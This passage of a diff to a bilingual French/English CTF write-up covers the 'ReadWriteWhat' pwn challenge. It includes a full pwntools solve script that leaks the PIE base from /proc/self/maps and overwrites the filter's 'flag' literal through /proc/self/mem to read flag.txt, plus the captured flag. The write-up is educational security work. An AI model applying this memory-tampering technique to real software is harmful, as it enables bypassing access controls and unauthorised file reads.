+    <span class="c1"># 3. Lire flag.txt : le filtre strstr(path, &quot;flag&quot;) ne matche plus</span>
+    <span class="n">menu</span><span class="p">()</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;flag.txt&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;0&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;200&#39;</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;--- end ---&#39;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">out</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s1">&#39;replace&#39;</span><span class="p">))</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s1">&#39;shellmates\{[^}]+\}&#39;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="lire-flagtxt-et-confirmer-le-flag">Lire flag.txt et confirmer le flag</h2>
+<p>Une fois le filtre neutralisé, il ne reste qu&rsquo;à rouvrir le menu <code>View</code> et demander <code>flag.txt</code> :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">)</span>
 <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>                <span class="c1"># View a file</span>
 <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;flag.txt&#39;</span><span class="p">)</span>
 <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;0&#39;</span><span class="p">)</span>
 <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;200&#39;</span><span class="p">)</span>
 <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;--- end ---&#39;</span><span class="p">)</span></code></pre></div>
-<p>Sortie contre le service distant :</p>
+<p>La sortie contre le service distant confirme le bon déroulement :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[+] Base PIE: 0x5576dcf30000
 [*] Wrote 4 bytes.
 --- 56 bytes ---
@@ -229,44 +261,163 @@ shellmates{pr0c_s3lf_m3m_d03snt_c4r3_4b0ut_p3rm1ss10ns}
 
 --- end ---
 FLAG: shellmates{pr0c_s3lf_m3m_d03snt_c4r3_4b0ut_p3rm1ss10ns}</code></pre></div>
-<h2 id="5-pourquoi-ca-marche">5. Pourquoi ça marche</h2>
+<p>Deux petites choses valent la peine d&rsquo;être gardées en tête pendant l&rsquo;écriture du script : le binaire étant PIE, l&rsquo;adresse de <code>"flag"</code> n&rsquo;est pas <code>0x2014</code> mais <code>base + 0x2014</code>, et sans <code>/proc/self/maps</code> l&rsquo;écriture tomberait à côté. Par ailleurs, il ne faut pas oublier de consommer la sortie jusqu&rsquo;au prompt <code>&gt;</code> entre deux actions, sinon un <code>sendline</code> trop tôt désynchronise l&rsquo;exploit. Enfin, les contournements naïfs du type <code>./fla%67.txt</code> ou <code>fla?.txt</code> ne marchent pas ici : <code>open</code> ne fait ni expansion de shell ni wildcard, le noyau attend le nom exact. C&rsquo;est bien le filtre en mémoire qu&rsquo;il faut modifier.</p>
+<h2 id="le-flag">Le flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{pr0c_s3lf_m3m_d03snt_c4r3_4b0ut_p3rm1ss10ns}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<p>ReadWriteWhat is a pwn challenge (id 76, dynamic) served at <code>nc pwn-readwritewhat.challenges.bsides.shellmates.club 11411</code>. We are given <code>dist.zip</code> containing the source <code>main.c</code> and the binary <code>chall</code>. The statement is very short: &ldquo;A tiny file editor. View any file, edit any file. Except the flag, of course. The flag is in <code>flag.txt</code>.&rdquo; The final flag is <code>shellmates{pr0c_s3lf_m3m_d03snt_c4r3_4b0ut_p3rm1ss10ns}</code>.</p>
+<h2 id="en-a-file-editor-that-filters-the-word-flag">A file editor that filters the word &ldquo;flag&rdquo;</h2>
+<p>The program is a small command-line file editor with three options: <code>1. View a file</code>, <code>2. Edit a file</code>, <code>3. Quit</code>. The goal is to read <code>flag.txt</code>, but a protection blocks any path containing <code>flag</code>. The open function is as follows:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">static</span><span class="w"> </span><span class="kt">int</span><span class="w"> </span><span class="nf">open_file</span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">flags</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">path</span><span class="p">[</span><span class="mi">128</span><span class="p">];</span>
+<span class="w">    </span><span class="n">read_line</span><span class="p">(</span><span class="s">&quot;Path: &quot;</span><span class="p">,</span><span class="w"> </span><span class="n">path</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">path</span><span class="p">));</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">strstr</span><span class="p">(</span><span class="n">path</span><span class="p">,</span><span class="w"> </span><span class="s">&quot;flag&quot;</span><span class="p">))</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Nope, not that one.&quot;</span><span class="p">);</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="mi">-1</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">fd</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">open</span><span class="p">(</span><span class="n">path</span><span class="p">,</span><span class="w"> </span><span class="n">flags</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">fd</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Can&#39;t open it.&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">fd</span><span class="p">;</span>
+<span class="p">}</span></code></pre></div>
+<p>The filter is a simple <code>strstr(path, "flag")</code>. It forbids neither the special files under <code>/proc</code> nor modifying the process&rsquo;s own memory. The other two functions rely on classic primitives:</p>
 <ul>
-<li>Le filtre est une <strong>blocklist appliquée avant <code>open</code></strong> : il vérifie le chemin
-  fourni, mais rien n&rsquo;empêche d&rsquo;utiliser des fichiers spéciaux de <code>/proc</code>.</li>
-<li><code>/proc/self/maps</code> donne un <strong>leak d&rsquo;adresse</strong> du binaire PIE sans faiblesse
-  mémoire.</li>
-<li><code>/proc/self/mem</code> donne un <strong>primitif d&rsquo;écriture arbitraire</strong> dans l&rsquo;espace
-  d&rsquo;adressage du processus. Le noyau autorise l&rsquo;écriture dans les pages
-  privées en lecture seule du processus lui-même, ce qui permet de modifier le
-  littéral de <code>.rodata</code> utilisé par <code>strstr</code>.</li>
-<li>Une fois le filtre neutralisé, le programme exécute normalement
-  <code>open("flag.txt", O_RDONLY)</code> et nous affiche le contenu.</li>
+<li><code>view_file()</code> opens with <code>O_RDONLY</code>, seeks with <code>lseek(fd, off, SEEK_SET)</code>, reads <code>size</code> bytes with <code>read</code>, then prints the content;</li>
+<li><code>edit_file()</code> opens with <code>O_WRONLY</code>, reads an offset and hexadecimal data, then writes with <code>write(fd, data, n)</code> at that offset.</li>
 </ul>
-<h2 id="6-pieges-de-debutant">6. Pièges de débutant</h2>
-<ul>
-<li><strong>Chercher un contournement du type <code>./fla%67.txt</code> ou <code>fla?.txt</code>.</strong> <code>open</code>
-  ne fait pas d&rsquo;expansion de shell ni de wildcard ; le noyau attend le nom
-  exact. Il faut soit un alias/symlink vers flag, soit modifier le filtre
-  lui-même.</li>
-<li><strong>Oublier que le binaire est PIE.</strong> L&rsquo;adresse de <code>"flag"</code> n&rsquo;est pas
-  <code>0x2014</code> mais <code>base + 0x2014</code> ; sans <code>/proc/self/maps</code>, l&rsquo;écriture tombe à
-  côté.</li>
-<li><strong>Écrire en ASCII <code>"78787878"</code> dans <code>/proc/self/mem</code>.</strong> Le menu <code>Edit</code>
-  attend des octets en hexadécimal ; <code>78787878</code> est interprété comme les
-  octets <code>0x78</code> (<code>'x'</code>), ce qui est bien ce qu&rsquo;on veut.</li>
-<li><strong>S&rsquo;étonner de pouvoir écrire dans <code>.rodata</code>.</strong> Les permissions de pages
-  s&rsquo;appliquent aux accès mémoire classiques du processus ; <code>/proc/self/mem</code>
-  passe par un autre chemin du noyau, avec <code>FOLL_FORCE</code>, et permet de modifier
-  ces pages privées.</li>
-<li><strong>Oublier de lire/consommer la sortie jusqu&rsquo;au prompt <code>&gt;</code></strong> entre chaque
-  action : le menu réaffiche des lignes, et un <code>sendline</code> trop tôt peut être
-  désynchronisé.</li>
-</ul>
-<h2 id="7-fichiers-produits">7. Fichiers produits</h2>
-<ul>
-<li><code>challenges/pwn/readwritewhat/solve.py</code> — exploit complet et testé contre le service distant</li>
-<li><code>challenges/pwn/readwritewhat/chall</code> — binaire extrait de <code>dist.zip</code></li>
-</ul>
+<p>The binary is PIE with a canary and Full RELRO, but none of that matters here: this is not a ROP challenge. The only thing that matters is where the literal string <code>"flag"</code> used by the filter lives:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ strings -t x chall | grep -i flag
+2014 flag
+
+$ readelf -S chall | grep rodata
+[18] .rodata  PROGBITS  0000000000002000 ...</code></pre></div>
+<p>The string therefore sits in <code>.rodata</code> at file/binary offset <code>0x2014</code>. Since the binary is PIE, its runtime address is <code>base_PIE + 0x2014</code>.</p>
+<p><img loading="lazy" decoding="async" alt="Ghidra — decompilation of main() for ReadWriteWhat" src="../assets/img/bsides/ghidra-readwritewhat.png"></p>
+<p><em>Ghidra screenshot: the file editor menu and the allowed-path handling.</em></p>
+<h2 id="en-reading-our-own-memory-through-procselfmaps">Reading our own memory through /proc/self/maps</h2>
+<p>The idea is to combine two Linux special files. The first, <code>/proc/self/maps</code>, is readable through the <code>View</code> menu and lists the process&rsquo;s memory regions with their base addresses and the binary path. The second, <code>/proc/self/mem</code>, is writable through the <code>Edit</code> menu with <code>O_WRONLY</code> and exposes the entire memory of the current process. Writing to it modifies the process&rsquo;s bytes, including in a region normally marked read-only such as <code>.rodata</code>, because the kernel uses <code>FOLL_FORCE</code> for <code>/proc/self/mem</code> on the process&rsquo;s private pages.</p>
+<p>So the plan has three steps:</p>
+<ol>
+<li>read <code>/proc/self/maps</code> to find the PIE base of <code>chall</code>;</li>
+<li>compute <code>target = base + 0x2014</code>;</li>
+<li>edit <code>/proc/self/mem</code> at offset <code>target</code> with the bytes <code>xxxx</code> (<code>78787878</code> in hexadecimal).</li>
+</ol>
+<p>From there, <code>strstr(path, "flag")</code> finds nothing anymore since the in-memory literal has become <code>"xxxx"</code>. We can then open <code>flag.txt</code> with <code>View</code> and read the flag. The process needs no special privileges to write to its own memory through <code>/proc/self/mem</code>, which is exactly what the flag text reminds us.</p>
+<h2 id="en-reading-the-mappings-to-find-the-pie-base">Reading the mappings to find the PIE base</h2>
+<p>The first step is to consume the menu prompt and ask to view <code>/proc/self/maps</code> at offset 0 for 4096 bytes:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>                <span class="c1"># View a file</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/proc/self/maps&#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;0&#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;4096&#39;</span><span class="p">)</span>
+<span class="n">maps</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">--- end ---&#39;</span><span class="p">)</span></code></pre></div>
+<p>Then we look for the binary&rsquo;s line:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s1">&#39;^([0-9a-f]+)-[0-9a-f]+ r--p 00000000 .*?/chall\s*$&#39;</span><span class="p">,</span> <span class="n">maps</span><span class="p">,</span> <span class="n">re</span><span class="o">.</span><span class="n">M</span><span class="p">)</span>
+<span class="n">base</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">),</span> <span class="mi">16</span><span class="p">)</span></code></pre></div>
+<p>Locally, the output looks like this:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>555f21ba7000-555f21ba8000 r--p 00000000 ... /tmp/.../chall
+555f21ba8000-555f21ba9000 r-xp 00001000 ... /tmp/.../chall
+...</code></pre></div>
+<p>The first <code>r--p 00000000</code> line corresponds to the binary loaded at offset 0: its first address is the PIE base.</p>
+<h2 id="en-overwriting-the-filter-in-rodata">Overwriting the filter in .rodata</h2>
+<p>Once <code>target = base + 0x2014</code> is computed, we go through the <code>Edit</code> menu to open <code>/proc/self/mem</code> and write at that offset:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">target</span> <span class="o">=</span> <span class="n">base</span> <span class="o">+</span> <span class="mh">0x2014</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;2&#39;</span><span class="p">)</span>                <span class="c1"># Edit a file</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/proc/self/mem&#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">target</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Data (hex): &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;78787878&#39;</span><span class="p">)</span>  <span class="c1"># &quot;xxxx&quot;</span>
+<span class="c1"># -&gt; Wrote 4 bytes.</span></code></pre></div>
+<p>The <code>Edit</code> menu expects hex bytes: <code>78787878</code> is therefore parsed as four <code>0x78</code> bytes, i.e. ASCII <code>"xxxx"</code>. After this write, the filter uses <code>"xxxx"</code> in memory and no path contains that substring anymore: <code>"flag"</code> is no longer blocked.</p>
+<h2 id="en-the-exploit-script">The exploit script</h2>
+<p>The complete script lives in <code>challenges/pwn/readwritewhat/solve.py</code>. It accepts a <code>local</code> argument to run the local binary, otherwise it connects to the remote service. It consumes prompts between actions to stay synchronized with the menu, which is essential because the program reprints several lines after each operation.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">ReadWriteWhat (pwn, id 76) — Shellmates BSides Algiers 2k26</span>
+
+<span class="sd">Le programme est un editeur de fichiers : &quot;View any file, edit any file&quot;,</span>
+<span class="sd">mais open_file() refuse tout chemin contenant la sous-chaine &quot;flag&quot; (strstr).</span>
+<span class="sd">Le binaire est PIE mais on peut lire /proc/self/maps pour retrouver sa base.</span>
+<span class="sd">La chaine litterale &quot;flag&quot; utilisee par strstr se trouve dans .rodata a</span>
+<span class="sd">l&#39;offset 0x2014. On ouvre /proc/self/mem en ecriture et on remplace ces</span>
+<span class="sd">4 octets par &quot;xxxx&quot; : le filtre ne matche plus, puis on view flag.txt.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span><span class="o">,</span><span class="w"> </span><span class="nn">re</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+<span class="n">os</span><span class="o">.</span><span class="n">chdir</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)))</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="s2">&quot;pwn-readwritewhat.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">11411</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">local</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;local&quot;</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">&#39;./chall&#39;</span><span class="p">)</span> <span class="k">if</span> <span class="n">local</span> <span class="k">else</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">menu</span><span class="p">():</span>
+        <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">)</span>
+
+    <span class="c1"># 1. Lire /proc/self/maps pour trouver la base PIE du binaire</span>
+    <span class="n">menu</span><span class="p">()</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/proc/self/maps&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;0&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;4096&#39;</span><span class="p">)</span>
+    <span class="n">maps</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">--- end ---&#39;</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s1">&#39;^([0-9a-f]+)-[0-9a-f]+ r--p 00000000 .*?/chall\s*$&#39;</span><span class="p">,</span> <span class="n">maps</span><span class="p">,</span> <span class="n">re</span><span class="o">.</span><span class="n">M</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="n">log</span><span class="o">.</span><span class="n">error</span><span class="p">(</span><span class="s2">&quot;Base PIE introuvable dans /proc/self/maps&quot;</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="n">maps</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s1">&#39;replace&#39;</span><span class="p">))</span>
+        <span class="n">sys</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+    <span class="n">base</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">),</span> <span class="mi">16</span><span class="p">)</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;Base PIE: </span><span class="si">{</span><span class="nb">hex</span><span class="p">(</span><span class="n">base</span><span class="p">)</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+    <span class="c1"># 2. Ecrire &quot;xxxx&quot; par-dessus le litteral &quot;flag&quot; dans .rodata (base + 0x2014)</span>
+    <span class="n">target</span> <span class="o">=</span> <span class="n">base</span> <span class="o">+</span> <span class="mh">0x2014</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+    <span class="n">menu</span><span class="p">()</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;2&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/proc/self/mem&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">target</span><span class="p">)</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Data (hex): &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;78787878&#39;</span><span class="p">)</span>  <span class="c1"># &quot;xxxx&quot;</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">))</span>
+
+    <span class="c1"># 3. Lire flag.txt : le filtre strstr(path, &quot;flag&quot;) ne matche plus</span>
+    <span class="n">menu</span><span class="p">()</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;flag.txt&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;0&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;200&#39;</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;--- end ---&#39;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">out</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s1">&#39;replace&#39;</span><span class="p">))</span>
